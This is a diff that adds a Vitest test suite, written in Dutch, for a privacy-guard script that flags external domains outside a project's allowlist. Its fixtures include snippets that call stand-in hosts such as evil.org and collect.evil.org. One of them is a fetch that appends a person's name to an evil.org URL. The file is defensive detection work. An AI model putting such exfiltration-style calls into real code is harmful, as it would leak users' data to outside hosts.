@@ -1,0 +1,267 @@
+// @vitest-environment node
+import { mkdirSync, mkdtempSync, rmSync, writeFileSync } from 'node:fs'
+import { tmpdir } from 'node:os'
+import { join } from 'node:path'
+import { afterEach, describe, expect, it } from 'vitest'
+import {
+  ConfigFout,
+  formatteer,
+  isToegestaan,
+  laadAllowlist,
+  run,
+  scanBestanden,
+  scanBronnen,
+  valideerAllowlist,
+  vindHosts,
+} from './privacy-guard.mjs'
+
+// Bewaakt ADR-0001 en architectuur §8.6 (#6): elk extern domein buiten de allowlist doet de
+// check falen. Vervangt de vroegere lettertypetest (#3): die gevallen staan hieronder.
+
+const ALLOWLIST = valideerAllowlist({
+  domeinen: [
+    { domein: 'www.w3.org', soort: 'tekst', reden: 'XML-namespace' },
+    { domein: 'react.dev', soort: 'tekst', reden: 'Tekst van foutmeldingen' },
+    { domein: 'graph.microsoft.com', soort: 'verbinding', reden: 'ADR-0002' },
+  ],
+})
+
+function overtredingen(pad, inhoud) {
+  return scanBestanden([{ pad, inhoud }], ALLOWLIST)
+}
+
+describe('privacy-guard: moet falen', () => {
+  it.each([
+    ['fetch naar example.com in .ts', 'src/a.ts', "fetch('https://example.com')", 'example.com'],
+    ['WebSocket', 'src/a.ts', "new WebSocket('wss://evil.example.net')", 'evil.example.net'],
+    ['ws zonder tls', 'src/a.ts', "new WebSocket('ws://evil.org/s')", 'evil.org'],
+    ['ftp', 'src/a.ts', "const x = 'ftp://files.evil.org/a'", 'files.evil.org'],
+    [
+      'CSS @import url() naar Google Fonts',
+      'src/a.css',
+      "@import url('https://fonts.googleapis.com/css2?family=X');",
+      'fonts.googleapis.com',
+    ],
+    ['CSS @import met string naar Typekit', 'src/a.css', '@import "https://use.typekit.net/abc.css";', 'use.typekit.net'],
+    ['CSS protocol-relatief in url()', 'src/a.css', 'src: url(//fonts.gstatic.com/x.woff2);', 'fonts.gstatic.com'],
+    ['CSS protocol-relatief in @import', 'src/a.css', "@import '//fonts.gstatic.com/x.css';", 'fonts.gstatic.com'],
+    ['Bunny Fonts', 'src/a.css', 'src: url(https://fonts.bunny.net/inter/x.woff2);', 'fonts.bunny.net'],
+    ['jsDelivr', 'src/a.ts', "import('https://cdn.jsdelivr.net/npm/x')", 'cdn.jsdelivr.net'],
+    ['unpkg', 'index.html', '<script src="https://unpkg.com/x"></script>', 'unpkg.com'],
+    ['SVG image href', 'public/p.svg', '<svg><image href="https://tracker.net/p.png"/></svg>', 'tracker.net'],
+    ['SVG xlink:href protocol-relatief', 'public/p.svg', '<svg><image xlink:href="//tracker.net/p.png"/></svg>', 'tracker.net'],
+    ['HTML script protocol-relatief', 'index.html', '<script src="//cdn.example.org/x.js"></script>', 'cdn.example.org'],
+    ['srcset absoluut', 'index.html', '<img srcset="a.png 1x, https://cdn.evil.org/b.png 2x">', 'cdn.evil.org'],
+    ['srcset protocol-relatief als tweede kandidaat', 'index.html', '<img srcset="a.png 1x, //cdn.evil.org/b.png 2x">', 'cdn.evil.org'],
+    ['form action', 'index.html', '<form action="//collect.evil.org/f">', 'collect.evil.org'],
+    ['video poster', 'index.html', "<video poster='//img.evil.org/p.jpg'>", 'img.evil.org'],
+    ['hoofdletters', 'src/a.ts', "fetch('HTTPS://Fonts.GoogleAPIs.com/x')", 'fonts.googleapis.com'],
+    ['host met poort', 'src/a.ts', "fetch('https://evil.org:8443/')", 'evil.org'],
+    ['host met credentials', 'src/a.ts', "fetch('https://user:pw@evil.org/')", 'evil.org'],
+    ['host met slotpunt', 'src/a.ts', "fetch('https://evil.org./')", 'evil.org'],
+    ['IPv4-adres', 'src/a.ts', "fetch('http://192.0.2.1/')", '192.0.2.1'],
+    ['IPv6-adres', 'src/a.ts', "fetch('http://[2001:db8::1]:80/')", '[2001:db8::1]'],
+    ['subdomein van w3.org', 'src/a.ts', "fetch('https://x.www.w3.org/')", 'x.www.w3.org'],
+    ['subdomein van react.dev', 'src/a.ts', "fetch('https://evil.react.dev/')", 'evil.react.dev'],
+    ['react.dev als suffix', 'src/a.ts', "fetch('https://notreact.dev/')", 'notreact.dev'],
+    ['example.com', 'src/a.ts', "'https://example.com/x'", 'example.com'],
+    ['JSON-geëscapete URL', 'dist/a.json', '{"u":"https:\\/\\/evil.org\\/x"}', 'evil.org'],
+    ['data-src (lazy loading)', 'index.html', '<img data-src="//cdn.evil.org/x.png">', 'cdn.evil.org'],
+    ['DSL-syntax met vierkante haak', 'src/a.ts', '[qr: https://evil.org]', 'evil.org'],
+    ['JSX-attribuut', 'src/a.tsx', "<img src={'//cdn.evil.org/x.png'} />", 'cdn.evil.org'],
+  ])('%s', (_naam, pad, inhoud, host) => {
+    const gevonden = overtredingen(pad, inhoud)
+    expect(gevonden.map((o) => o.host)).toEqual([host])
+  })
+
+  it('vindt meerdere treffers en geeft het juiste regelnummer', () => {
+    const gevonden = overtredingen('src/a.ts', "// ok\nfetch('https://a.evil.org')\n\nfetch('https://b.evil.org')")
+    expect(gevonden.map((o) => [o.regel, o.host])).toEqual([
+      [2, 'a.evil.org'],
+      [4, 'b.evil.org'],
+    ])
+  })
+
+  it('markeert een host die geen geldige hostnaam is, zonder de ruwe tekst te tonen', () => {
+    // Een URL die in runtime wordt opgebouwd, kunnen we niet controleren: liever falen dan
+    // stil doorlaten.
+    const gevonden = overtredingen('src/a.ts', 'fetch(`https://${host}/x`)')
+    expect(gevonden).toHaveLength(1)
+    expect(gevonden[0].host).toBe('(ongeldige host)')
+  })
+
+  it('markeert een niet-ASCII-hostnaam (IDN-homoniemen)', () => {
+    const gevonden = overtredingen('src/a.ts', "fetch('https://exämple.org/')")
+    expect(gevonden.map((o) => o.host)).toEqual(['(ongeldige host)'])
+  })
+})
+
+describe('privacy-guard: moet slagen', () => {
+  it.each([
+    ['SVG-namespace', 'public/a.svg', '<svg xmlns="http://www.w3.org/2000/svg"></svg>'],
+    ['gereserveerd .example', 'src/a.ts', "qr('https://voorbeeld.example/contact')"],
+    ['DSL-syntax met vierkante haak', 'src/a.ts', '[qr: https://voorbeeld.example]'],
+    ['gereserveerd .test', 'src/a.ts', "'https://app.test/'"],
+    ['gereserveerd .invalid', 'src/a.ts', "'https://x.invalid/'"],
+    ['gereserveerd .localhost', 'src/a.ts', "'http://app.localhost:5173/'"],
+    ['data-URL', 'src/a.css', 'background: url(data:image/png;base64,iVBORw0KGgo=);'],
+    ['blob-URL', 'src/a.ts', "img.src = 'blob:'"],
+    ['mailto', 'src/a.ts', "'mailto:a@b.be'"],
+    ['relatieve url()', 'src/a.css', 'background: url(./x.svg);'],
+    ['absoluut pad', 'index.html', '<link rel="icon" href="/vite.svg" />'],
+    ['domein uit de allowlist', 'src/a.ts', "fetch('https://graph.microsoft.com/v1.0/me')"],
+    ['JS-commentaar is geen protocol-relatieve URL', 'src/a.ts', '// fonts.example.org is niet meer nodig'],
+    ['URL-schema zonder host (opbouw van een prefix)', 'src/a.ts', "s.startsWith('https://')"],
+    ['beletselteken in commentaar', 'src/a.ts', '// een <img src="https://..."> mag niet'],
+  ])('%s', (_naam, pad, inhoud) => {
+    expect(overtredingen(pad, inhoud)).toEqual([])
+  })
+})
+
+describe('vindHosts', () => {
+  it('normaliseert naar kleine letters, zonder poort en slotpunt', () => {
+    expect(vindHosts('x HTTPS://WWW.W3.ORG.:443/x').map((t) => t.host)).toEqual(['www.w3.org'])
+  })
+})
+
+describe('isToegestaan', () => {
+  it('telt alleen exacte overeenkomst', () => {
+    expect(isToegestaan('www.w3.org', ALLOWLIST)).toBe(true)
+    expect(isToegestaan('w3.org', ALLOWLIST)).toBe(false)
+    expect(isToegestaan('x.www.w3.org', ALLOWLIST)).toBe(false)
+  })
+
+  it('laat example.com, .org en .net bewust niet toe', () => {
+    for (const host of ['example.com', 'example.org', 'example.net']) {
+      expect(isToegestaan(host, ALLOWLIST)).toBe(false)
+    }
+  })
+
+  it('laat een TLD die op een gereserveerde lijkt niet toe', () => {
+    expect(isToegestaan('evil.examples', ALLOWLIST)).toBe(false)
+    expect(isToegestaan('evilexample', ALLOWLIST)).toBe(false)
+  })
+})
+
+describe('allowlist valideren', () => {
+  const geldig = { domein: 'xeweb.be', soort: 'tekst', reden: 'Link naar de uitgever' }
+
+  it.each([
+    ['geen object', null],
+    ['geen lijst domeinen', {}],
+    ['entry zonder reden', { domeinen: [{ domein: 'xeweb.be', soort: 'tekst' }] }],
+    ['lege reden', { domeinen: [{ ...geldig, reden: '   ' }] }],
+    ['onbekende soort', { domeinen: [{ ...geldig, soort: 'cdn' }] }],
+    ['wildcard', { domeinen: [{ ...geldig, domein: '*.xeweb.be' }] }],
+    ['hoofdletters', { domeinen: [{ ...geldig, domein: 'XeWeb.be' }] }],
+    ['URL in plaats van domein', { domeinen: [{ ...geldig, domein: 'https://xeweb.be' }] }],
+    ['IP-adres', { domeinen: [{ ...geldig, domein: '192.0.2.1' }] }],
+    ['dubbel domein', { domeinen: [geldig, geldig] }],
+    ['onbekend veld', { domeinen: [{ ...geldig, extra: 1 }] }],
+  ])('weigert: %s', (_naam, json) => {
+    expect(() => valideerAllowlist(json)).toThrow(ConfigFout)
+  })
+
+  it('aanvaardt de echte allowlist van de repo', () => {
+    expect(() => laadAllowlist()).not.toThrow()
+  })
+})
+
+describe('run: exitcodes en uitvoer', () => {
+  const mappen = []
+  afterEach(() => {
+    for (const m of mappen.splice(0)) rmSync(m, { recursive: true, force: true })
+  })
+
+  function tijdelijkeRepo(allowlist, bestanden = {}) {
+    const root = mkdtempSync(join(tmpdir(), 'guard-'))
+    mappen.push(root)
+    const allowlistPad = join(root, 'allowlist.json')
+    writeFileSync(allowlistPad, typeof allowlist === 'string' ? allowlist : JSON.stringify(allowlist))
+    for (const [pad, inhoud] of Object.entries(bestanden)) {
+      mkdirSync(join(root, pad, '..'), { recursive: true })
+      writeFileSync(join(root, pad), inhoud)
+    }
+    return { root, allowlistPad }
+  }
+
+  function draai(opties) {
+    const uit = []
+    const fout = []
+    const code = run({ ...opties, log: (s) => uit.push(s), fout: (s) => fout.push(s) })
+    return { code, uit: uit.join('\n'), fout: fout.join('\n') }
+  }
+
+  it('geeft 2 bij een allowlist-entry zonder reden', () => {
+    const repo = tijdelijkeRepo({ domeinen: [{ domein: 'xeweb.be', soort: 'tekst' }] }, { 'dist/a.js': 'x' })
+    expect(draai({ ...repo, modus: 'dist' }).code).toBe(2)
+  })
+
+  it('geeft 2 bij een onleesbare allowlist', () => {
+    const repo = tijdelijkeRepo('{ geen json', { 'dist/a.js': 'x' })
+    expect(draai({ ...repo, modus: 'dist' }).code).toBe(2)
+  })
+
+  it('geeft 2 als er nul bestanden gescand worden', () => {
+    const repo = tijdelijkeRepo({ domeinen: [] })
+    mkdirSync(join(repo.root, 'dist'))
+    expect(draai({ ...repo, modus: 'dist' }).code).toBe(2)
+  })
+
+  it('geeft 2 als dist niet bestaat', () => {
+    const repo = tijdelijkeRepo({ domeinen: [] })
+    expect(draai({ ...repo, modus: 'dist' }).code).toBe(2)
+  })
+
+  it('geeft 0 zonder overtredingen en 1 met overtredingen', () => {
+    const goed = tijdelijkeRepo({ domeinen: [] }, { 'dist/a.js': "x='https://voorbeeld.example'" })
+    expect(draai({ ...goed, modus: 'dist' }).code).toBe(0)
+    const fout = tijdelijkeRepo({ domeinen: [] }, { 'dist/a.js': "fetch('https://example.com')" })
+    expect(draai({ ...fout, modus: 'dist' }).code).toBe(1)
+  })
+
+  it('scant ook tekstbestanden met een andere extensie in dist, maar slaat binaire over', () => {
+    const repo = tijdelijkeRepo(
+      { domeinen: [] },
+      { 'dist/robots.txt': 'Sitemap: https://evil.org/s.xml', 'dist/x.png': Buffer.from([0x89, 0, 0x68, 0x74]) },
+    )
+    const r = draai({ ...repo, modus: 'dist' })
+    expect(r.code).toBe(1)
+    expect(r.fout).toMatch(/^dist\/robots\.txt:1\s+evil\.org$/m)
+  })
+
+  it('toont pad:regel en host, nooit de rest van de regel', () => {
+    const repo = tijdelijkeRepo(
+      { domeinen: [] },
+      { 'dist/a.js': "ok\nconst naam = 'Jolien Verhaegen'; fetch('https://evil.org/?n=' + naam)" },
+    )
+    const r = draai({ ...repo, modus: 'dist' })
+    expect(r.code).toBe(1)
+    const alles = r.uit + '\n' + r.fout
+    expect(alles).toMatch(/dist\/a\.js:2\s+evil\.org/)
+    expect(alles).not.toContain('Jolien')
+    expect(alles).not.toContain('fetch')
+    expect(alles).not.toContain('?n=')
+  })
+})
+
+describe('formatteer', () => {
+  it('geeft één regel per overtreding', () => {
+    expect(formatteer([{ pad: 'src/a.ts', regel: 3, host: 'evil.org' }])).toEqual(['src/a.ts:3  evil.org'])
+  })
+})
+
+describe('integratie: de echte repo', () => {
+  // Vervangt src/geenExterneLettertypes.test.ts: de broncode van deze repo bevat geen enkel
+  // extern domein buiten de allowlist, ook geen lettertype-CDN.
+  it('scanBronnen vindt bestanden en nul overtredingen', () => {
+    const { bestanden, overtredingen } = scanBronnen()
+    expect(bestanden.length).toBeGreaterThan(20)
+    expect(bestanden).toContain('index.html')
+    expect(bestanden).toContain('docs/seats.html')
+    expect(bestanden).toContain('public/vite.svg')
+    expect(bestanden).toContain('src/app.css')
+    expect(bestanden.some((p) => /\.test\./.test(p))).toBe(false)
+    expect(overtredingen).toEqual([])
+  })
+})
